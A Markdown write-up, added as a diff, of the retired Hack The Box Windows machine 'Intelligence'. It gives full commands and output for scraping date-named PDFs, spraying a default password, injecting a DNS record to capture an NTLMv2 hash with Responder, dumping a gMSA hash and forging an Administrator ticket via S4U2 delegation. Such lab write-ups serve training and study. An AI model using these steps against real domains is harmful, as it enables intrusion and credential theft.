@@ -1,0 +1,396 @@
+---
+title: "Intelligence"
+description: "HackTheBox Intelligence: date-named PDFs leak the default password and usernames, a DNS record forces HTTP NTLM coercion for Ted.Graves, and itsupport ReadGMSAPassword plus svc_int constrained delegation give a Kerberos shell."
+date: "2027-01-01"
+difficulty: "Medium"
+published: true
+---
+
+# Intelligence
+
+[Machine link](https://app.hackthebox.com/machines/Intelligence)
+
+---
+
+## Machine Information
+
+| | |
+|---|---|
+| **Name** | Intelligence |
+| **Platform** | Hack The Box |
+| **Difficulty** | Medium |
+| **OS** | Windows |
+| **Release** | 2021-07-03, retired 2021-11-27 |
+| **Target** | 10.129.95.154 |
+| **Domain** | intelligence.htb |
+| **Attack vector** | Date-based PDF scraping and metadata extraction, user enumeration, password spraying, DNS record injection, HTTP NTLM coercion, gMSA password dump, constrained delegation and S4U2 |
+
+## Summary
+
+Intelligence is a medium difficulty Windows machine that showcases a number of common attacks in an Active Directory environment. After retrieving internal PDF documents stored on the web server (by brute-forcing a common naming scheme) and inspecting their contents and metadata, which reveal a default password and a list of potential AD users, password spraying leads to the discovery of a valid user account, granting initial foothold on the system. A scheduled PowerShell script that sends authenticated requests to web servers based on their hostname is discovered; by adding a custom DNS record, it is possible to force a request that can be intercepted to capture the hash of a second user, which is easily crackable. This user is allowed to read the password of a group managed service account, which in turn has constrained delegation access to the domain controller, resulting in a shell with administrative privileges.
+
+---
+
+## Enumeration
+
+### Nmap Scan
+
+```bash
+nmap -sC -sV 10.129.95.154
+```
+
+```text
+PORT     STATE SERVICE           VERSION
+53/tcp   open  domain            Simple DNS Plus
+80/tcp   open  http              Microsoft IIS httpd 10.0
+|_http-title: Intelligence
+88/tcp   open  kerberos-sec      Microsoft Windows Kerberos
+135/tcp  open  msrpc             Microsoft Windows RPC
+139/tcp  open  netbios-ssn       Microsoft Windows netbios-ssn
+389/tcp  open  ldap              Microsoft Windows Active Directory LDAP (Domain: intelligence.htb, Site: Default-First-Site-Name)
+445/tcp  open  microsoft-ds?
+464/tcp  open  kpasswd5?
+593/tcp  open  ncacn_http        Microsoft Windows RPC over HTTP 1.0
+636/tcp  open  ldapssl?
+3268/tcp open  ldap              Microsoft Windows Active Directory LDAP (Domain: intelligence.htb, Site: Default-First-Site-Name)
+3269/tcp open  globalcatLDAPssl?
+Service Info: Host: DC; OS: Windows
+```
+
+```bash
+echo "10.129.95.154 intelligence.htb" | sudo tee -a /etc/hosts
+```
+
+### Task 1
+
+**What is the domain name for the domain that Intelligence is a domain controller for?**
+
+```bash
+netexec smb 10.129.95.154
+```
+
+```text
+SMB  10.129.95.154  445  DC  [*] Windows 10 / Server 2019 Build 17763 x64 (name:DC) (domain:intelligence.htb) (signing:True) (SMBv1:None) (Null Auth:True)
+```
+
+**Answer:** `intelligence.htb`
+
+### Task 2
+
+**What is the relative path of the directory on the website that holds PDFs with a date-based naming scheme?**
+
+From the webpage we can see two download buttons.
+
+**Answer:** `/documents`
+
+### Task 3
+
+**What is the default password for new accounts at Intelligence Corp?**
+
+Noticing the only difference in the PDF URL is the date, we can guess them. Changing the day of the month got several, like `http://intelligence.htb/documents/2020-12-30-upload.pdf`, which talked about **Internal IT Update**. With this, let's create scripts to enumerate for more:
+
+```python
+#!/usr/bin/env python3
+
+import datetime
+
+import requests
+
+t = datetime.datetime(2020, 1, 1)
+end = datetime.datetime(2021, 7, 4)
+
+while True:
+    url = t.strftime("http://intelligence.htb/documents/%Y-%m-%d-upload.pdf")
+    resp = requests.get(url)
+    if resp.status_code == 200:
+        print(url)
+    t = t + datetime.timedelta(days=1)
+    if t >= end:
+        break
+```
+
+The script found over 100 date-named PDFs. A second script searches their text for keywords and collects the `/Creator` metadata into a `users` file:
+
+```python
+#!/usr/bin/env python3
+
+import datetime
+import io
+
+import PyPDF2
+import requests
+
+t = datetime.datetime(2020, 1, 1)
+end = datetime.datetime(2021, 7, 4)
+keywords = [
+    "user",
+    "password",
+    "account",
+    "intelligence",
+    "htb",
+    "login",
+    "service",
+    "new",
+]
+users = set()
+
+while t < end:
+    url = t.strftime("http://intelligence.htb/documents/%Y-%m-%d-upload.pdf")
+    resp = requests.get(url)
+
+    if resp.status_code == 200:
+        with io.BytesIO(resp.content) as data:
+            pdf = PyPDF2.PdfReader(data)
+
+            if pdf.metadata and pdf.metadata.get("/Creator"):
+                users.add(pdf.metadata["/Creator"])
+
+            for page in pdf.pages:
+                text = page.extract_text() or ""
+
+                if any(k in text.lower() for k in keywords):
+                    print(f"==={url}===\n{text}")
+
+    t += datetime.timedelta(days=1)
+
+with open("users", "w") as f:
+    f.write("\n".join(sorted(users)))
+```
+
+Install `PyPDF2` and `requests` in a virtual environment, then run the keyword search:
+
+```bash
+python3 -m venv pdf-env
+source pdf-env/bin/activate
+python3 keysearch.py
+```
+
+```text
+===http://intelligence.htb/documents/2020-06-04-upload.pdf===
+New Account Guide
+Welcome to Intelligence Corp!
+Please login using your username and the default password of:
+NewI…9876
+After logging in please change your password as soon as possible.
+===http://intelligence.htb/documents/2020-12-30-upload.pdf===
+Internal IT Update
+There has recently been some outages on our web servers. Ted has gotten a
+script in place to help notify us if this happens again.
+Also, after discussion following our recent security audit we are in the process
+of locking down our service accounts.
+```
+
+**Answer:** `NewI…9876`
+
+### Task 4
+
+**What user has left their password as the default password?**
+
+Use kerbrute to enumerate valid users from the `/Creator` metadata list:
+
+```bash
+kerbrute userenum --dc 10.129.95.154 -d intelligence.htb users
+```
+
+```text
+[+] VALID USERNAME:       Darryl.Harris@intelligence.htb
+[+] VALID USERNAME:       Brian.Morris@intelligence.htb
+...
+[+] VALID USERNAME:       Tiffany.Molina@intelligence.htb
+...
+Done! Tested 30 usernames (30 valid) in 0.582 seconds
+```
+
+Filter the usernames to lowercase and spray the default password:
+
+```bash
+grep 'VALID USERNAME:' users | awk '{print $NF}' | cut -d@ -f1 | tr A-Z a-z > users
+netexec smb intelligence.htb -u users -p 'NewI…9876' --continue-on-success --no-brute
+```
+
+```text
+SMB  10.129.95.154  445  DC  [-] intelligence.htb\darryl.harris:NewI…9876 STATUS_LOGON_FAILURE
+...
+SMB  10.129.95.154  445  DC  [+] intelligence.htb\tiffany.molina:NewI…9876
+...
+```
+
+**Answer:** `tiffany.molina`
+
+### Task 5
+
+**What is the name of the SMB share that holds home directories for users on Intelligence?**
+
+```bash
+crackmapexec smb intelligence.htb -u 'tiffany.molina' -p 'NewI…9876' --shares
+```
+
+```text
+SMB  intelligence.htb  445  DC  [+] intelligence.htb\tiffany.molina:NewI…9876
+SMB  intelligence.htb  445  DC  Share           Permissions  Remark
+SMB  intelligence.htb  445  DC  -----           -----------  ------
+SMB  intelligence.htb  445  DC  IPC$            READ         Remote IPC
+SMB  intelligence.htb  445  DC  IT              READ
+SMB  intelligence.htb  445  DC  NETLOGON        READ         Logon server share
+SMB  intelligence.htb  445  DC  SYSVOL          READ         Logon server share
+SMB  intelligence.htb  445  DC  Users           READ
+```
+
+**Answer:** `users`
+
+### Task 6: User Flag
+
+**Submit the flag located on the Tiffany.Molina user's desktop.**
+
+```console
+smbclient //10.129.95.154/Users -U 'tiffany.molina'
+smb: \> cd Tiffany.Molina\Desktop\
+smb: \Tiffany.Molina\Desktop\> get user.txt
+❯ cat user.txt
+0144…723b
+```
+
+---
+
+## Privilege Escalation
+
+### Task 7
+
+**What is the name of the PowerShell script in the SMB Share that Tiffany.Molina can access and contains a comment saying that it runs every 5 minutes?**
+
+Download `downdetector.ps1` from the `IT` share and read it:
+
+```bash
+smbclient //10.129.95.154/It -U 'tiffany.molina'
+smb: \> get downdetector.ps1
+cat downdetector.ps1
+```
+
+```powershell
+# Check web server status. Scheduled to run every 5min
+Import-Module ActiveDirectory
+foreach($record in Get-ChildItem "AD:DC=intelligence.htb,CN=MicrosoftDNS,DC=DomainDnsZones,DC=intelligence,DC=htb" | Where-Object Name -like "web*")  {
+try {
+$request = Invoke-WebRequest -Uri "http://$($record.Name)" -UseDefaultCredentials
+if(.StatusCode -ne 200) {
+Send-MailMessage -From 'Ted Graves <Ted.Graves@intelligence.htb>' -To 'Ted Graves <Ted.Graves@intelligence.htb>' -Subject "Host: $($record.Name) is down"
+}
+} catch {}
+}
+```
+
+**Answer:** `downdetector.ps1`
+
+### Task 8
+
+**What is the Ted.Graves user's password?**
+
+Add a DNS `A` record for `webb` pointing to our IP, so the scheduled script sends an authenticated HTTP request with `-UseDefaultCredentials` to Responder:
+
+```bash
+python3 dnstool.py -u 'intelligence\Tiffany.Molina' -p 'NewI…9876' 10.129.95.154 -a add -r webb -d 10.10.15.70 -t A
+sudo responder -I tun0
+```
+
+```text
+[HTTP] NTLMv2 Client   : 10.129.95.154
+[HTTP] NTLMv2 Username : intelligence\Ted.Graves
+[HTTP] NTLMv2 Hash     : TED.GRAVES::intelligence:795e…[truncated]
+```
+
+Crack the hash with hashcat in autodetect mode:
+
+```bash
+hashcat -a 0 graves.hash /usr/share/wordlists/rockyou.txt
+```
+
+```text
+TED.GRAVES::intelligence:795e…[truncated]:Mr.T…ddy
+```
+
+**Answer:** `Mr.T…ddy`
+
+### Task 9
+
+**What permissions does the itsupport group have over the svc_int user?**
+
+Run `bloodhound-python` and upload the resulting JSON to BloodHound:
+
+```bash
+bloodhound-python -d intelligence.htb -u Ted.Graves -p 'Mr.T…ddy' -ns 10.129.95.154 -c All
+```
+
+TGT retrieval fails with a name resolution error for `dc.intelligence.htb`, so BloodHound.py falls back to NTLM authentication and completes collection (43 users, 55 groups). Start the BloodHound UI with `bloodhound-start` (web UI at `http://127.0.0.1:8080`, default `admin` / `admin`) and inspect the `itsupport` group:
+
+![BloodHound node for ITSUPPORT@INTELLIGENCE.HTB](/images/writeups/hackthebox/intelligence-bloodhound.png)
+
+The group has `ReadGMSAPassword` over `svc_int$`.
+
+**Answer:** `ReadGMSAPassword`
+
+### Task 10
+
+**What permission does the svc_int account have over the DC?**
+
+Use `gMSADumper` from `https://github.com/micahvandeusen/gMSADumper` to retrieve the gMSA password hash:
+
+```bash
+python gMSADumper.py -u Ted.Graves -p 'Mr.T…ddy' -d intelligence.htb -l 10.129.95.154
+```
+
+```text
+Users or groups who can read password for svc_int$:
+ > DC$
+ > itsupport
+svc_int$:::bf23…bf8a
+```
+
+BloodHound shows the delegation right that `svc_int$` holds over the DC.
+
+**Answer:** `AllowedToDelegate`
+
+### Root Flag
+
+**Submit the flag located on the administrator user's desktop.**
+
+Sync the clock to the DC, request a service ticket impersonating `Administrator` via S4U2self and S4U2Proxy using the `svc_int$` gMSA hash, and connect with `wmiexec.py -k`:
+
+```bash
+sudo timedatectl set-ntp false
+sudo ntpdate 10.129.95.154
+getST.py -spn WWW/dc.intelligence.htb -impersonate Administrator intelligence.htb/svc_int -hashes :bf23…bf8a
+```
+
+```text
+[*] Getting TGT for user
+[*] Impersonating Administrator
+[*] Requesting S4U2self
+[*] Requesting S4U2Proxy
+[*] Saving ticket in Administrator@WWW_dc.intelligence.htb@INTELLIGENCE.HTB.ccache
+```
+
+```bash
+export KRB5CCNAME=Administrator@WWW_dc.intelligence.htb@INTELLIGENCE.HTB.ccache
+echo "10.129.95.154 dc.intelligence.htb" | sudo tee -a /etc/hosts
+wmiexec.py -k -no-pass dc.intelligence.htb
+```
+
+```console
+C:\Users\Administrator\Desktop>type root.txt
+9eb0…8afa
+```
+
+<div className="max-w-[420px] mx-auto">
+
+![You have solved Intelligence](/images/writeups/hackthebox/intelligence-solved.png)
+
+</div>
+
+---
+
+## Lessons Learned
+
+- **Predictable document names leak the whole playbook.** Iterating `/documents/%Y-%m-%d-upload.pdf` and reading PDF text and `/Creator` metadata produced both the default password and the domain user list.
+- **Default credentials still pay off.** Spraying the documented default password found `tiffany.molina`, who could read the `IT` and `Users` shares.
+- **A DNS record turns a monitoring script into NTLM coercion.** Adding `webb` made `downdetector.ps1` authenticate to Responder as `Ted.Graves`, whose NTLMv2 hash cracked with rockyou.
+- **gMSA rights plus constrained delegation equal domain admin.** `itsupport`'s `ReadGMSAPassword` exposed the `svc_int$` hash, and S4U2 gave a Kerberos service ticket impersonating `Administrator` for `wmiexec.py -k`.
